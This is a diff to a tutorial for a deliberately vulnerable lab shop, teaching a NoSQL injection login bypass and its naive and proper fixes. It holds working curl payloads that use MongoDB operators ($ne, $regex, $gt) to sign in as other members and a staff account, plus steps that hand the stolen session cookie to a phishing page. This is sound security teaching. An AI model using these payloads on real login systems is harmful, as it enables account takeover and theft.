@@ -14,6 +14,9 @@ copy: 2
 guide-1-field: member
 guide-2-field: code
 guide-2-submit: default
+guide-15-field: member
+guide-16-field: code
+guide-16-submit: default
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Injection_Prevention_Cheat_Sheet.html
 source: shop/src/variants/nosqli-login-bypass
 ---
@@ -54,14 +57,20 @@ one.
 of a code, and keep the session cookie the shop hands back:
 
 ```attacker-terminal
-curl -s -c ~/club.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":"anna.berg","code":{"$ne":null}}'
+curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":"anna.berg","code":{"$ne":null}}'
 ```
 
-`303 -> …/club`: the shop signs you in as Anna and redirects you to her page. Open it with the
-session:
+`303 -> …/club`: the shop signs you in as Anna. The attacker's own browser is the Victim pane, so hand
+it the stolen session:
 
 ```attacker-terminal
-curl -s -b ~/club.jar http://shop:3000/v/nosqli-login-bypass/vulnerable/club | grep -oE 'Welcome back, [^<]*|[0-9 ]+ points|[A-Z]+-[0-9A-Z]+'
+/opt/tools/jar-cookie.py ~/vulnerable.jar nordvik_club | /opt/tools/use-cookie.py nosqli-login-bypass/vulnerable
+```
+
+and open the attacker's page, which sets the cookie and lands on the Club:
+
+```attacker-web
+phish/use-cookie-nosqli-login-bypass
 ```
 
 Anna's name, her points and her vouchers: the real member page, without her code. Look at the trace
@@ -69,28 +78,65 @@ strip: it shows the filter the shop sent to MongoDB, with your operator inside i
 Anna Berg, the first name in the member index):
 
 ```attacker-terminal
-curl -s -c ~/club.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":{"$ne":null},"code":{"$ne":null}}'
+curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":{"$ne":null},"code":{"$ne":null}}'
 ```
 
-And this one signs in as the staff account and its `STAFF-40` voucher:
+And this one signs in as the staff account:
 
 ```attacker-terminal
-curl -s -c ~/club.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":"nordvik.staff","code":{"$regex":"^"}}'
+curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":"nordvik.staff","code":{"$regex":"^"}}'
 ```
 
-**3. Naive fix.** Switch to *Naive fix* (press `2`) and send the first command again with `/naive/`
-in the address. The shop answers `400`: someone added a blocklist for `$ne`. MongoDB has plenty of
-other operators:
+Hand it over and open the page again: the staff account and its `STAFF-40` voucher.
 
 ```attacker-terminal
-curl -s -c ~/club.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/naive/club/login -H 'content-type: application/json' -d '{"member":"anna.berg","code":{"$gt":""}}'
+/opt/tools/jar-cookie.py ~/vulnerable.jar nordvik_club | /opt/tools/use-cookie.py nosqli-login-bypass/vulnerable
 ```
 
-Open the page with the second command, `/naive/` in the address, and you are Anna again.
+```attacker-web
+phish/use-cookie-nosqli-login-bypass
+```
 
-**4. Fixed.** Switch to *Fixed* (press `3`) and send the bodies again. Each one is refused, and the
-trace shows the filter the shop builds: plain strings, each wrapped in `$eq`. A real member still
-signs in: `erik.lund` with the code `4821`.
+**3. Naive fix.** Switch to *Naive fix* (press `2`). Someone added a blocklist for `$ne`, and the shop
+answers `400`:
+
+```attacker-terminal
+curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/naive/club/login -H 'content-type: application/json' -d '{"member":"anna.berg","code":{"$ne":null}}'
+```
+
+MongoDB has plenty of other operators:
+
+```attacker-terminal
+curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/naive/club/login -H 'content-type: application/json' -d '{"member":"anna.berg","code":{"$gt":""}}'
+```
+
+Hand over the session and open the page, and you are Anna again:
+
+```attacker-terminal
+/opt/tools/jar-cookie.py ~/naive.jar nordvik_club | /opt/tools/use-cookie.py nosqli-login-bypass/naive
+```
+
+```attacker-web
+phish/use-cookie-nosqli-login-bypass
+```
+
+**4. Fixed.** Switch to *Fixed* (press `3`). The first body is refused, and the trace shows the filter
+the shop builds: plain strings, each wrapped in `$eq`:
+
+```attacker-terminal
+curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/fixed/club/login -H 'content-type: application/json' -d '{"member":"anna.berg","code":{"$ne":null}}'
+```
+
+The jar stays empty, so there is nothing to hand over. A real member still signs in: `erik.lund` with
+the code `4821`.
+
+```victim
+erik.lund
+```
+
+```victim
+4821
+```
 
 ## Why
 
